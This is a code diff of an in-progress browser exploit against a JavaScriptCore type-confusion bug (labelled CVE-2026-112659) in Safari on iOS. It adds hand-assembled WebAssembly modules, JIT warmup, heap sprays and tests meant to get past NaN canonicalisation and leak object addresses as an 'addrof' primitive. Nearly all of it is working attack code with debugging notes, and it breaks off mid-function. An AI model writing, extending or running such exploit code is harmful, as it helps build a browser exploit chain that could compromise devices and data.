@@ -49,63 +49,203 @@ function fallbackCopy(text, btn) {
 }
 
 // ============================================================
-// Helpers
+// Core helpers
 // ============================================================
 const _f64 = new Float64Array(1);
 const _big = new BigUint64Array(_f64.buffer);
 function f2i(f) { _f64[0] = f; return _big[0]; }
 function i2f(i) { _big[0] = BigInt(i); return _f64[0]; }
 function hex(n) { return '0x' + BigInt(n).toString(16).padStart(16, '0'); }
-function hx(n)  { return '0x' + BigInt(n).toString(16); }
 
 // ============================================================
-// STAGE 1 — CVE-2026-112659 — v13
+// STAGE 1 — CVE-2026-112659 — v14
 //
-// CONFIRMED FROM v10–v12:
-//   - Type confusion IS active: interpreter sees object, JIT sees NaN
-//   - JSC on iOS 26.5.2 uses ArrayWithContiguous for ALL cross-realm arrays
-//     (no method produces ArrayWithDouble across realm boundary)
-//   - purifyNaN fires on loadDouble path → 0x7ff8...
-//   - ArrayBuffer backing != GC aux heap (different allocators)
+// CONFIRMED FROM v10–v13:
+//   - Type confusion ACTIVE: interpreter sees object, JIT sees NaN
+//   - valueOf fires: object IS in slot[0], it's live and accessed
+//   - JSON.stringify confirms object in slot[0] (serialized as {"_D_":56797})
+//   - purifyNaN fires on ALL JS float read paths AND write paths (JIT storeDouble too)
+//   - Atomics.load on BigInt64Array reads RAW bits (no purifyNaN on integer path)
+//   - SAB grooming (8192 × 64-byte SABs) → 0 overlaps with butterfly
+//   - Int32 speculation → 0 (zero — pointer low 32 bits all zero? Or JSC returns 0 for objects)
 //
-// THE ACTUAL PROBLEM:
-//   confused[0] butterfly stores: 0xFFFF_ptr (NaN-boxed JSValue)
-//   JIT reads via loadDouble → purifyNaN → 0x7ff8...
-//   We need a read path that skips purifyNaN.
+// THE KEY QUESTION FOR v14:
+//   Does purifyNaN fire BEFORE or AT the JS→WASM f64 argument boundary?
 //
-// v13 APPROACH — THREE PARALLEL TRACKS:
+//   When JS calls a WASM function with a double argument, JSC must convert
+//   the JSValue to an f64 to pass it to WASM. This conversion path may or
+//   may not go through purifyNaN.
 //
-// TRACK A: Atomics.load on BigInt64Array via SAB
-//   SharedArrayBuffer can be accessed via BigInt64Array + Atomics.
-//   Atomics.load reads raw 64-bit integer — NO float conversion, NO purifyNaN.
-//   If we can get a SAB that shares backing memory with confused[0]'s butterfly slot,
-//   Atomics.load gives us the raw JSValue bits.
-//   Problem: SAB uses mmap, GC aux uses jsMalloc — normally separate.
-//   BUT: We can try to groom the allocator by pre-allocating exact-size SABs,
-//   freeing them in a pattern, then creating the confused array.
+//   HYPOTHESIS: The JS→WASM boundary uses a DIFFERENT conversion path than
+//   the JS-side loadDouble. Specifically, for a confused array element:
+//     - JS loadDouble: hits SpeculativeJIT::compileGetByValOnDoubleSpectulation → purifyNaN
+//     - JS→WASM argument: hits Wasm::JSToWasm thunk → may use direct memory read
 //
-// TRACK B: JSC JSObject inline property exploit
-//   Instead of reading the confused array directly, we use the type confusion
-//   to corrupt an object's inline property storage.
-//   confused[0] = victim_obj (via interpreter, sets the JSValue correctly)
-//   Then use a DIFFERENT JIT path that reads confused[0] as a 32-bit int
-//   (Int32 speculation instead of double speculation)
+//   If the thunk reads the JSValue directly from the butterfly without going
+//   through purifyNaN, then inside WASM we have the raw 0xFFFF_ptr bits.
+//   We can then:
+//     1. Store those bits to WASM linear memory via f64.store
+//     2. Read back via BigInt64Array(wasm.mem) using i64.load
+//     3. No JS purifyNaN ever touches those bits!
 //
-// TRACK C: OOB read via confused array length exploit
-//   The confused array thinks it's ArrayWithDouble but has ArrayWithContiguous data.
-//   Use the length field to do an OOB read into adjacent GC memory.
-//   Adjacent memory may contain other JSValues with 0xFFFF top bits.
+// v14 PLAN — THREE WASM APPROACHES:
 //
-// TRACK D: Float64Array on a DataView that aliases confused array slot
-//   Get a DataView whose underlying buffer overlaps confused[0]'s butterfly.
-//   DataView.getBigUint64() reads raw bits — bypasses purifyNaN.
+// APPROACH 1: Direct f64 argument passing
+//   JS calls wasm_read_f64(confused[0]) → inside WASM, f64.store to mem → read as i64
+//   The critical moment: when JS evaluates confused[0] to pass as argument,
+//   does it call purifyNaN? Possibly yes (same loadDouble path).
+//   BUT: the slot might be read differently in this context.
 //
-// TRACK E: toString valueOf trick
-//   Make confused[0] appear as a number via valueOf/toString.
-//   The valueOf trick: if confused[0] is treated as an object with valueOf,
-//   we can intercept the number conversion and log the internal JSValue.
+// APPROACH 2: Array element passed via WASM table / externref
+//   Pass the confused ARRAY itself to WASM as an externref.
+//   WASM reads array[0] via externref.get — a different JSC code path than JS GetByVal.
+//   Then reinterpret inside WASM and store to memory.
+//   externref may not be available in Safari's WASM implementation.
+//
+// APPROACH 3: WASM memory.copy from JS TypedArray backed by butterfly
+//   Use WebAssembly.Memory and try to get it to alias the butterfly.
+//   Then read via WASM i64.load — bypasses JS entirely.
+//   Same grooming problem as SAB approach.
+//
+// APPROACH 4: The valueOf trick — steal the address via BigInt return
+//   We KNOW valueOf fires on confused[0]. The victim's valueOf can return
+//   ANYTHING including a BigInt. If we make valueOf return a BigInt encoding
+//   of `this` (the victim object), and we set up the victim with known structure...
+//   Problem: inside valueOf, `this` is the victim — we still can't get its address.
+//   UNLESS: we use a Proxy as the victim.
+//
+// APPROACH 5: Proxy as victim — intercept ALL property accesses
+//   Make the victim a Proxy. The Proxy handler intercepts:
+//   - get(target, prop) — fires when any property is read
+//   - set(target, prop, val) — fires on write
+//   Most importantly: if JSC tries to read a hidden class property or
+//   any internal field during the type confusion handling, we might catch it.
+//   The Proxy cannot give us the JSValue address directly but...
+//   it can tell us WHAT JSC is trying to read from the object during confusion.
+//
+// APPROACH 6 (BEST BET): Post-write interpreter reinterpret
+//   From v13: writing craft_double to confused[0] via JIT makes
+//   interpreter see type=number (NaN), not object.
+//   BUT: what if we write to a DIFFERENT slot of the confused array?
+//   Slots 1-7 contain clean doubles (2.2, 3.3, ... 8.8).
+//   If we write i2f(victim_jsvalue) into slot[1] via JIT...
+//   then read confused[1] via interpreter...
+//   the interpreter might see the JSValue at slot[1] as an object!
+//   The twist: we need to know victim's JSValue first (the address).
+//   BOOTSTRAP: use valueOf to get a cross-reference.
+//   Step 1: victim = { valueOf() { return 2.2; } }
+//   Step 2: confused[1] is naturally 2.2 (from the double array)
+//   Step 3: when JIT reads confused[1], it gets 2.2 (a valid double, not purified)
+//   Step 4: but interpreter access of confused[1] — what does it see?
+//           If ArrayWithContiguous (which it IS), interpreter sees JSValue at slot[1]
+//           which is the double 2.2 encoded as JSValue (not a pointer)
+//   This direction is getting circular. Need the WASM path.
+//
 // ============================================================
 
+// ============================================================
+// Build WASM modules
+// ============================================================
+
+// WASM Module A: f64 argument → reinterpret as i64 → store to mem → read BigInt
+// Tests if purifyNaN fires BEFORE the JS→WASM call boundary
+//
+// (module
+//   (memory (export "mem") 1)
+//   (func (export "f64_to_i64_mem") (param f64) (result i64)
+//     i32.const 0
+//     local.get 0
+//     f64.store
+//     i32.const 0
+//     i64.load
+//   )
+//   (func (export "reinterpret") (param f64) (result i64)
+//     local.get 0
+//     i64.reinterpret_f64
+//   )
+//   (func (export "write_f64") (param i32) (param f64)
+//     local.get 0
+//     local.get 1
+//     f64.store
+//   )
+//   (func (export "read_i64") (param i32) (result i64)
+//     local.get 0
+//     i64.load
+//   )
+// )
+
+function buildWasmA() {
+  // Hand-assembled WAT → WASM bytes
+  // Minimal module with 4 exports
+  return new Uint8Array([
+    // Magic + version
+    0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
+
+    // Type section (4 types)
+    0x01, 0x17,
+      0x04,
+      // type 0: (f64) -> i64
+      0x60, 0x01,0x7c, 0x01,0x7e,
+      // type 1: (f64) -> i64  (same, reinterpret)
+      0x60, 0x01,0x7c, 0x01,0x7e,
+      // type 2: (i32, f64) -> void
+      0x60, 0x02,0x7f,0x7c, 0x00,
+      // type 3: (i32) -> i64
+      0x60, 0x01,0x7f, 0x01,0x7e,
+
+    // Function section
+    0x03, 0x05, 0x04, 0x00,0x01,0x02,0x03,
+
+    // Memory section: 1 page
+    0x05, 0x03, 0x01, 0x00,0x01,
+
+    // Export section
+    0x07, 0x3c,
+      0x05,
+      // "mem"
+      0x03,0x6d,0x65,0x6d, 0x02,0x00,
+      // "f64_to_i64_mem"
+      0x0e,0x66,0x36,0x34,0x5f,0x74,0x6f,0x5f,0x69,0x36,0x34,0x5f,0x6d,0x65,0x6d, 0x00,0x00,
+      // "reinterpret"
+      0x0b,0x72,0x65,0x69,0x6e,0x74,0x65,0x72,0x70,0x72,0x65,0x74, 0x00,0x01,
+      // "write_f64"
+      0x09,0x77,0x72,0x69,0x74,0x65,0x5f,0x66,0x36,0x34, 0x00,0x02,
+      // "read_i64"
+      0x08,0x72,0x65,0x61,0x64,0x5f,0x69,0x36,0x34, 0x00,0x03,
+
+    // Code section
+    0x0a, 0x20,
+      0x04,
+      // func 0: f64_to_i64_mem — store to mem[0], load as i64
+      0x08, 0x00,
+        0x41,0x00,         // i32.const 0
+        0x20,0x00,         // local.get 0
+        0x39,0x03,0x00,    // f64.store align=3 offset=0
+        0x41,0x00,         // i32.const 0
+        0x29,0x03,0x00,    // i64.load align=3 offset=0
+        0x0b,
+      // func 1: reinterpret — direct i64.reinterpret_f64
+      0x04, 0x00,
+        0x20,0x00,         // local.get 0
+        0xbd,              // i64.reinterpret_f64
+        0x0b,
+      // func 2: write_f64(offset, val)
+      0x06, 0x00,
+        0x20,0x00,         // local.get 0
+        0x20,0x01,         // local.get 1
+        0x39,0x03,0x00,    // f64.store
+        0x0b,
+      // func 3: read_i64(offset) -> i64
+      0x05, 0x00,
+        0x20,0x00,         // local.get 0
+        0x29,0x03,0x00,    // i64.load
+        0x0b,
+  ]);
+}
+
+// ============================================================
+// Setup
+// ============================================================
 let iframeRealm = null;
 
 async function init() {
@@ -122,18 +262,16 @@ async function init() {
     document.body.appendChild(f);
   });
   await new Promise(r => setTimeout(r, 50));
-  L.ok(`iframe ready, crossOriginIsolated=${crossOriginIsolated}, SAB=${typeof SharedArrayBuffer!=='undefined'}`);
+  L.ok(`iframe ready, crossOriginIsolated=${crossOriginIsolated}`);
 }
 
-// JIT functions
 function do_spread_arr(x) { return [...x]; }
-function do_spread_sum(x) { const r=[...x]; return r[0]+r[1]+r[2]; }
 const _rc_buf = new Float64Array(16);
 function rawCopy(src, dst, idx) { dst[0] = src[idx]; }
-function rawCopyN(src, dst, n) { for(let i=0;i<n;i++) dst[i]=src[i]; }
 
 async function jit_warmup() {
   const ld = [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8];
+  function do_spread_sum(x) { const r=[...x]; return r[0]+r[1]+r[2]; }
   let s=0;
   for(let i=0;i<500000;i++) s+=do_spread_sum(ld);
   for(let i=0;i<500000;i++) rawCopy(ld,_rc_buf,i&7);
@@ -144,452 +282,342 @@ async function jit_warmup() {
 }
 
 // ============================================================
-// TRACK A: Atomics.load via BigInt64Array on SAB
-// Goal: get SAB backing to overlap with confused array butterfly
+// TEST 1: WASM instantiation sanity check
 // ============================================================
-async function track_A_atomics() {
-  L.info('=== TRACK A: Atomics.load SAB grooming ===');
+async function test_wasm_sanity(wasm_exports) {
+  L.info('=== TEST 1: WASM sanity ===');
+  const { mem, f64_to_i64_mem, reinterpret, write_f64, read_i64 } = wasm_exports;
 
-  if (typeof SharedArrayBuffer === 'undefined') { L.warn('No SAB'); return; }
-  if (typeof Atomics === 'undefined') { L.warn('No Atomics'); return; }
+  // Test with known value: 1.1
+  const known = 1.1;
+  const known_bits = f2i(known);
+  const wasm_via_mem = f64_to_i64_mem(known);
+  const wasm_reinterp = reinterpret(known);
+  L.info(`f2i(1.1)         = ${hex(known_bits)}`);
+  L.info(`wasm f64→mem→i64 = ${hex(BigInt.asUintN(64, wasm_via_mem))}`);
+  L.info(`wasm reinterpret  = ${hex(BigInt.asUintN(64, wasm_reinterp))}`);
 
-  // SAB-based BigInt64Array read is purifyNaN-free
-  // Test: can Atomics.load read raw bits?
-  const test_sab = new SharedArrayBuffer(64);
-  const test_big = new BigInt64Array(test_sab);
-  // Write a NaN bit pattern as raw integer
-  Atomics.store(test_big, 0, BigInt.asIntN(64, 0xffff000012345678n));
-  const readback = BigInt.asUintN(64, Atomics.load(test_big, 0));
-  L.ok(`Atomics BigInt64 test: wrote 0xffff000012345678n, read ${hex(readback)}`);
-  if (readback === 0xffff000012345678n) {
-    L.crit('Atomics.load reads raw bits! No purifyNaN on integer path!');
+  if (BigInt.asUintN(64, wasm_via_mem) === known_bits &&
+      BigInt.asUintN(64, wasm_reinterp) === known_bits) {
+    L.ok('WASM sanity PASSED — both paths return correct bits for 1.1');
+  } else {
+    L.err('WASM sanity FAILED — bits mismatch!');
   }
 
-  // Now try to get SAB to overlap with confused array butterfly
-  // Strategy: allocate many SABs, free some in pattern, create confused array,
-  // scan all SABs for 0xFFFF top bits (which would be JSValue pointers)
-
-  const victim = { _A_: 0xAAAA, x: [1,2,3] };
-  const SAB_SIZE = 64;  // 8 × 8 bytes = standard butterfly for 8-element array
-  const N = 8192;
-
-  L.info(`Grooming: allocating ${N} SABs of ${SAB_SIZE} bytes...`);
-  const sabs = [];
-  const bigints = [];
-  for (let i = 0; i < N; i++) {
-    const s = new SharedArrayBuffer(SAB_SIZE);
-    const b = new BigInt64Array(s);
-    for (let j = 0; j < 8; j++) {
-      Atomics.store(b, j, BigInt(i * 8 + j));  // fingerprint
-    }
-    sabs.push(s);
-    bigints.push(b);
-  }
-  L.ok(`Allocated ${N} SABs`);
-
-  // Free half in alternating pattern to create holes
-  // (can't truly free in JS, but nulling refs lets GC reclaim)
-  const freed_indices = [];
-  for (let i = 1; i < N; i += 2) {
-    freed_indices.push(i);
-    sabs[i] = null;
-    bigints[i] = null;
-  }
-  L.info(`Nulled ${freed_indices.length} SAB refs (GC holes)`);
-
-  // Trigger GC
-  for (let i = 0; i < 10; i++) {
-    new Array(100000).fill(0);
-  }
-
-  // Now create confused array — butterfly should land in a freed slot
-  const foreign = iframeRealm._mkmix(victim);
-  const confused = do_spread_arr(foreign);
-  L.info('Created confused array after SAB grooming');
-
-  // Scan surviving SABs for JSValue patterns (0xFFFF top 16 bits)
-  let found = 0;
-  for (let i = 0; i < N; i++) {
-    if (!bigints[i]) continue;
-    for (let j = 0; j < 8; j++) {
-      const raw = BigInt.asUintN(64, Atomics.load(bigints[i], j));
-      if ((raw >> 48n) === 0xffffn) {
-        L.crit(`SAB[${i}][${j}] = ${hex(raw)} ← JSValue PTR!`);
-        L.crit(`  victim addr = ${hex(raw & 0xffffffffffffn)}`);
-        found++;
-      }
-      // Also check for modified fingerprints
-      const expected = BigInt(i * 8 + j);
-      const actual = BigInt.asUintN(64, Atomics.load(bigints[i], j));
-      if (actual !== expected && (actual >> 48n) !== 0xffffn) {
-        L.warn(`SAB[${i}][${j}] modified: was ${expected}, now ${hex(actual)}`);
-      }
-    }
-  }
-  if (found === 0) L.info('Track A: no overlap found');
-  else L.crit(`Track A: ${found} JSValue pointers found via Atomics!`);
-
-  return found > 0;
-}
-
-// ============================================================
-// TRACK B: Int32 / HeapBigInt speculation trick
-// What if we warm JIT to speculate Int32 instead of double?
-// Int32 path reads the low 32 bits of the JSValue.
-// For 0xFFFF_XXXX_ptr: low 32 bits = bottom of pointer
-// Not the full address but tells us something
-// ============================================================
-async function track_B_int32_spec() {
-  L.info('=== TRACK B: Int32 speculation read ===');
-
-  const victim = { _B_: 0xBBBB };
-
-  // Warm with INT arrays so JIT speculates Int32 for slot reads
-  function read_slot0_int(arr) { return arr[0] | 0; }
-  const int_arr = [42, 0, 0, 0, 0, 0, 0, 0];
-  for (let i = 0; i < 100000; i++) read_slot0_int(int_arr);
-  L.ok('read_slot0_int warmed as Int32');
-
-  const foreign = iframeRealm._mkmix(victim);
-  const confused = do_spread_arr(foreign);
-
-  // Read slot 0 via Int32 speculation (arr[0] | 0)
-  const int_read = read_slot0_int(confused);
-  L.info(`confused[0] | 0 = ${int_read} = 0x${(int_read >>> 0).toString(16)}`);
-  L.info('(If this is a low-32-bit pointer fragment, we have partial addrof)');
-
-  // Also try ToInt32 via other paths
-  const via_or = confused[0] | 0;
-  const via_shift = confused[0] >> 0;
-  const via_uint = confused[0] >>> 0;
-  L.info(`confused[0] | 0 = ${via_or} (${hex(BigInt(via_or >>> 0))})`);
-  L.info(`confused[0] >> 0 = ${via_shift}`);
-  L.info(`confused[0] >>> 0 = ${via_uint} = 0x${via_uint.toString(16)}`);
-
-  // Try unary + (toNumber)
-  const via_plus = +confused[0];
-  L.info(`+confused[0] = ${via_plus} (NaN? ${isNaN(via_plus)})`);
-
-  // Try Number() conversion
-  const via_num = Number(confused[0]);
-  L.info(`Number(confused[0]) = ${via_num} (NaN? ${isNaN(via_num)})`);
-
-  // The object at confused[0] — can we control its valueOf?
-  // If we can intercept valueOf on the victim, we can smuggle bits
-  L.info('--- valueOf smuggling test ---');
-  let captured_this_ptr = null;
-  const victim2 = {
-    _B2_: 0xCCCC,
-    valueOf() {
-      // This runs when JS tries to convert victim2 to a number
-      // Can we access 'this' address here?
-      captured_this_ptr = this;
-      return 1.1;  // return a known double
-    }
-  };
-  const foreign2 = iframeRealm._mkmix(victim2);
-  const confused2 = do_spread_arr(foreign2);
-
-  // Force number conversion of confused2[0]
-  // This should trigger valueOf if the slot is treated as an object
-  const result = confused2[0] + 0;
-  L.info(`confused2[0] + 0 = ${result} (expect 1.1 if valueOf fired)`);
-  L.info(`valueOf fired: ${captured_this_ptr !== null}`);
-  if (captured_this_ptr !== null) {
-    L.crit('valueOf was called! This means slot[0] is being accessed as an object');
-    L.crit('The object IS there — we just need to read its address bits');
+  // Test with crafted NaN
+  const craft = i2f(0xdeadbeefcafebaben);
+  const craft_wasm = BigInt.asUintN(64, reinterpret(craft));
+  L.info(`craft double bits: ${hex(f2i(craft))}`);
+  L.info(`wasm reinterpret:  ${hex(craft_wasm)}`);
+  if (craft_wasm === 0xdeadbeefcafebaben) {
+    L.crit('WASM reinterpret preserves crafted NaN bits! No purifyNaN in WASM!');
+  } else if (craft_wasm === 0x7ff8000000000000n) {
+    L.warn('WASM reinterpret ALSO canonicalizes NaN — purifyNaN fires at JS→WASM boundary');
+  } else {
+    L.warn(`WASM reinterpret: unexpected ${hex(craft_wasm)}`);
   }
 }
 
 // ============================================================
-// TRACK C: OOB read via confused array — read ADJACENT GC memory
-// The confused array has ArrayWithContiguous storage.
-// If we can make its length appear larger (via JIT confusion),
-// we can read slots beyond the actual array — adjacent butterfly
-// data may contain other JSValues (NaN-boxed pointers) we can
-// recognize and use to establish relative heap positions.
+// TEST 2: THE KEY TEST — pass confused[0] to WASM
+// Does purifyNaN fire before or at the JS→WASM f64 arg boundary?
 // ============================================================
-async function track_C_oob_read() {
-  L.info('=== TRACK C: Adjacent GC memory scan ===');
+async function test_wasm_confused(wasm_exports) {
+  L.info('=== TEST 2: WASM + confused array — THE KEY TEST ===');
+  const { mem, f64_to_i64_mem, reinterpret, write_f64, read_i64 } = wasm_exports;
 
-  // Spray many objects with known patterns right before confused array
-  const sentinels = [];
-  for (let i = 0; i < 100; i++) {
-    sentinels.push({ _sentinel_: 0xDEAD0000 + i, idx: i });
-  }
-
-  const victim = { _C_: 0xCCCC };
+  const victim = { _jb_: 0xBEEF, x: [1,2,3] };
   const foreign = iframeRealm._mkmix(victim);
   const confused = do_spread_arr(foreign);
 
-  // Check what's just past confused.length via JIT rawCopy
-  // If JIT doesn't bounds-check and butterfly has adjacent data...
-  L.info('Reading slots 0-15 via JIT rawCopy (8 is OOB):');
-  const big_buf = new Float64Array(32);
+  // Baseline: confused[0] via JIT (should be 0x7ff8...)
+  rawCopy(confused, _rc_buf, 0);
+  const jit_bits = f2i(_rc_buf[0]);
+  L.info(`confused[0] via JIT rawCopy: ${hex(jit_bits)}`);
+  L.info(`confused[0] via interpreter: type=${typeof confused[0]}`);
+
+  // THE KEY TEST: pass confused[0] directly to WASM as f64 argument
+  // If JSC evaluates confused[0] for the WASM call via a different code path,
+  // the raw JSValue bits (0xFFFF_ptr) may reach WASM before purifyNaN
+  let wasm_via_mem_bits, wasm_reinterp_bits;
   try {
-    rawCopyN(confused, big_buf, Math.min(confused.length, 16));
-    for (let i = 0; i < 16; i++) {
-      const bits = f2i(big_buf[i]);
-      const t16 = bits >> 48n;
-      const mark = t16 === 0xffffn ? ' ← JSValue PTR!' :
-                   bits === 0x7ff8000000000000n ? ' (canonical NaN)' :
-                   i >= confused.length ? ' (OOB)' : '';
-      if (i < confused.length || bits !== 0n) {
-        L.info(`  slot[${i}]: ${hex(bits)}${mark}`);
-      }
+    wasm_via_mem_bits = BigInt.asUintN(64, f64_to_i64_mem(confused[0]));
+    wasm_reinterp_bits = BigInt.asUintN(64, reinterpret(confused[0]));
+    L.info(`WASM f64→mem→i64 of confused[0]: ${hex(wasm_via_mem_bits)}`);
+    L.info(`WASM reinterpret of confused[0]:  ${hex(wasm_reinterp_bits)}`);
+
+    if ((wasm_via_mem_bits >> 48n) === 0xffffn) {
+      L.crit(`ADDROF CONFIRMED via WASM mem path! victim addr = ${hex(wasm_via_mem_bits & 0xffffffffffffn)}`);
+    } else if (wasm_via_mem_bits === 0x7ff8000000000000n) {
+      L.warn('WASM mem path: purifyNaN fired BEFORE WASM boundary — 0x7ff8...');
+    } else {
+      L.warn(`WASM mem path: unexpected bits ${hex(wasm_via_mem_bits)}`);
+    }
+
+    if ((wasm_reinterp_bits >> 48n) === 0xffffn) {
+      L.crit(`ADDROF CONFIRMED via WASM reinterpret! victim addr = ${hex(wasm_reinterp_bits & 0xffffffffffffn)}`);
+    } else if (wasm_reinterp_bits === 0x7ff8000000000000n) {
+      L.warn('WASM reinterpret: purifyNaN fired BEFORE WASM boundary — 0x7ff8...');
     }
   } catch(e) {
-    L.info(`OOB read threw: ${e.message}`);
+    L.err(`WASM confused[0] call threw: ${e.message}`);
   }
 
-  // Also spray arrays right after each other and check for adjacent data
-  L.info('Spraying 20 confused arrays and checking for adjacent JSValues...');
+  // Also try: write confused[0] to wasm mem via write_f64, then read as i64
+  // This separates the "get value" step from the "write to wasm mem" step
+  try {
+    const val = confused[0];  // evaluate in JS context
+    write_f64(0, val);        // pass to WASM and store
+    const stored = BigInt.asUintN(64, read_i64(0));
+    L.info(`write_f64(0, confused[0]) → read_i64(0) = ${hex(stored)}`);
+    if ((stored >> 48n) === 0xffffn) {
+      L.crit(`ADDROF via write_f64+read_i64! victim addr = ${hex(stored & 0xffffffffffffn)}`);
+    }
+  } catch(e) {
+    L.err(`write_f64 path threw: ${e.message}`);
+  }
+
+  // Also try: JIT-compiled wrapper that passes confused element to WASM
+  // The JIT may use a different call lowering than the interpreter
+  function wasm_call_via_jit(arr, fn) { return fn(arr[0]); }
+  // Warm with normal doubles
+  const warm_arr = [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8];
+  for (let i = 0; i < 100000; i++) wasm_call_via_jit(warm_arr, reinterpret);
+  L.ok('wasm_call_via_jit warmed with doubles');
+
+  // Now call with confused array — JIT will use ArrayWithDouble speculation
+  // The JIT lowering of a WASM call may differ from interpreter
+  try {
+    const jit_wasm_bits = BigInt.asUintN(64, wasm_call_via_jit(confused, reinterpret));
+    L.info(`JIT-compiled WASM call with confused[0]: ${hex(jit_wasm_bits)}`);
+    if ((jit_wasm_bits >> 48n) === 0xffffn) {
+      L.crit(`ADDROF via JIT→WASM call! victim addr = ${hex(jit_wasm_bits & 0xffffffffffffn)}`);
+    } else if (jit_wasm_bits === 0x7ff8000000000000n) {
+      L.warn('JIT→WASM: still purifyNaN');
+    } else {
+      L.warn(`JIT→WASM: interesting bits ${hex(jit_wasm_bits)}`);
+    }
+  } catch(e) {
+    L.err(`JIT WASM call threw: ${e.message}`);
+  }
+}
+
+// ============================================================
+// TEST 3: Spray confused arrays + read ALL via WASM
+// If WASM sees any 0xFFFF pattern across many confused arrays,
+// that's our addrof — even if it's not always reliable
+// ============================================================
+async function test_wasm_spray(wasm_exports) {
+  L.info('=== TEST 3: Spray 100 victims, read via WASM ===');
+  const { reinterpret } = wasm_exports;
+
+  const victims = [];
   const confused_arrays = [];
-  for (let i = 0; i < 20; i++) {
-    const v = { _spray_: i, data: i * 1000 };
+
+  for (let i = 0; i < 100; i++) {
+    const v = { _spray_: i, _idx_: i * 0x100 };
+    victims.push(v);
     const f = iframeRealm._mkmix(v);
     confused_arrays.push(do_spread_arr(f));
   }
 
+  let found = 0;
+  const results = [];
   for (let i = 0; i < confused_arrays.length; i++) {
-    rawCopy(confused_arrays[i], _rc_buf, 0);
-    const b = f2i(_rc_buf[0]);
-    const t16 = b >> 48n;
-    if (t16 === 0xffffn) {
-      L.crit(`confused_arrays[${i}][0] via JIT: ${hex(b)} ← POINTER!`);
-    } else if (b !== 0x7ff8000000000000n) {
-      L.warn(`confused_arrays[${i}][0]: ${hex(b)} (interesting)`);
+    try {
+      const bits = BigInt.asUintN(64, reinterpret(confused_arrays[i][0]));
+      if ((bits >> 48n) === 0xffffn) {
+        L.crit(`confused_arrays[${i}][0] via WASM: ${hex(bits)} ← POINTER!`);
+        L.crit(`  victim[${i}] addr = ${hex(bits & 0xffffffffffffn)}`);
+        found++;
+        results.push({ idx: i, bits });
+      } else if (bits !== 0x7ff8000000000000n) {
+        L.warn(`confused_arrays[${i}][0] via WASM: ${hex(bits)} (not NaN, not ptr!)`);
+        results.push({ idx: i, bits });
+      }
+    } catch(e) {
+      // ignore individual errors
     }
   }
+
+  if (found === 0) {
+    L.info('Test 3: no pointers found via WASM spray');
+    // Log first 5 results for diagnosis
+    for (let i = 0; i < Math.min(5, confused_arrays.length); i++) {
+      try {
+        const bits = BigInt.asUintN(64, reinterpret(confused_arrays[i][0]));
+        L.info(`  sample[${i}]: ${hex(bits)}`);
+      } catch(e) {}
+    }
+  } else {
+    L.crit(`Test 3: found ${found} pointers via WASM!`);
+  }
+  return results;
 }
 
 // ============================================================
-// TRACK D: DataView getBigUint64 as purifyNaN bypass
-// DataView.getBigUint64 returns BigInt — no float, no purifyNaN
-// If we can get a DataView over an ArrayBuffer that shares memory
-// with the confused array's butterfly slot[0], we win.
-//
-// New idea: transfer the confused array's data via structured clone
-// (postMessage to self) — does the clone preserve the JSValue bits?
+// TEST 4: Proxy victim — intercept what JSC reads during confusion
 // ============================================================
-async function track_D_dataview_clone() {
-  L.info('=== TRACK D: DataView + structured clone tricks ===');
+async function test_proxy_victim(wasm_exports) {
+  L.info('=== TEST 4: Proxy victim — intercept JSC accesses ===');
+  const { reinterpret } = wasm_exports;
 
-  const victim = { _D_: 0xDDDD };
-  const foreign = iframeRealm._mkmix(victim);
-  const confused = do_spread_arr(foreign);
-
-  // Test: does structuredClone preserve confused array's slot[0]?
-  // structuredClone deep-copies — during copy it reads each element
-  // The read happens via... what path? If it uses GetByVal it'll see the object.
-  try {
-    const cloned = structuredClone(confused);
-    L.info(`cloned[0] type: ${typeof cloned[0]}`);
-    rawCopy(cloned, _rc_buf, 0);
-    L.info(`cloned[0] via JIT: ${hex(f2i(_rc_buf[0]))}`);
-  } catch(e) {
-    L.info(`structuredClone threw: ${e.message}`);
-  }
-
-  // Test: Array.from on confused array
-  const from_arr = Array.from(confused);
-  L.info(`Array.from(confused)[0] type: ${typeof from_arr[0]}`);
-  rawCopy(from_arr, _rc_buf, 0);
-  L.info(`Array.from confused[0] via JIT: ${hex(f2i(_rc_buf[0]))}`);
-
-  // Test: spread into new local array via different operator
-  const spread_copy = [...confused];
-  L.info(`[...confused][0] type: ${typeof spread_copy[0]}`);
-  rawCopy(spread_copy, _rc_buf, 0);
-  L.info(`[...confused][0] via JIT: ${hex(f2i(_rc_buf[0]))}`);
-
-  // Test: JSON.stringify to intercept value
-  // If JSON.stringify hits confused[0] as an object, it calls toJSON/valueOf
-  try {
-    const json = JSON.stringify(confused);
-    L.info(`JSON.stringify(confused): ${json.slice(0, 80)}`);
-  } catch(e) {
-    L.info(`JSON.stringify threw: ${e.message}`);
-  }
-
-  // Test: Float64Array.from on confused
-  try {
-    const f64_from = new Float64Array(confused);
-    const big_from = new BigUint64Array(f64_from.buffer);
-    L.info(`Float64Array(confused)[0] = ${f64_from[0]}`);
-    L.info(`BigUint64 of that: ${hex(big_from[0])}`);
-    if ((big_from[0] >> 48n) === 0xffffn) {
-      L.crit(`Float64Array(confused) BigUint64[0] = ${hex(big_from[0])} ← JSValue PTR!`);
-    }
-  } catch(e) {
-    L.info(`Float64Array(confused) threw: ${e.message}`);
-  }
-
-  // Key test: use confused array as source for WASM memory.set
-  // WASM memory.copy from a JS array goes through a different path
-  const wasm_bytes = new Uint8Array([
-    0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
-    0x01, 0x10, 0x03,
-      0x60,0x01,0x7f,0x01,0x7c,
-      0x60,0x02,0x7f,0x7e,0x00,
-      0x60,0x02,0x7f,0x7c,0x00,
-    0x03, 0x04, 0x03, 0x00,0x01,0x02,
-    0x05, 0x03, 0x01, 0x00,0x01,
-    0x07, 0x2a, 0x04,
-      0x03,0x6d,0x65,0x6d, 0x02,0x00,
-      0x08,0x72,0x65,0x61,0x64,0x5f,0x69,0x36,0x34, 0x00,0x00,
-      0x09,0x77,0x72,0x69,0x74,0x65,0x5f,0x69,0x36,0x34, 0x00,0x01,
-      0x09,0x77,0x72,0x69,0x74,0x65,0x5f,0x66,0x36,0x34, 0x00,0x02,
-    0x0a, 0x1e, 0x03,
-      0x08, 0x00, 0x20,0x00, 0x29,0x03,0x00, 0xbf, 0x0b,
-      0x09, 0x00, 0x20,0x00, 0x20,0x01, 0x37,0x03,0x00, 0x0b,
-      0x09, 0x00, 0x20,0x00, 0x20,0x01, 0x39,0x03,0x00, 0x0b,
-  ]);
-  try {
